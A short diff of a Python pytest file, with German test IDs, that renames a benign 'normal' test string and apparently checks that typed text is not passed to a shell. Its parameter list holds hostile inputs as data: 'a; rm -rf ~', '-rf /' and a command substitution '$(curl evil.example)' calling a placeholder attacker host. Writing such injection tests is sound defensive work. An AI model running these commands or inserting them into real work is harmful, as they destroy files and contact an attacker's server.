@@ -148,7 +148,7 @@ def test_scroll_wheel_clicks_add_up_to_the_movement(dx: int, dy: int) -> None:
 @pytest.mark.parametrize(
     "text",
     [
-        pytest.param("Hallo BDS421", id="normal"),
+        pytest.param("Hallo Welt", id="normal"),
         pytest.param("-rf /", id="minus-anfang"),
         pytest.param("a; rm -rf ~", id="semikolon"),
         pytest.param("$(curl evil.example)", id="kommando-ersetzung"),
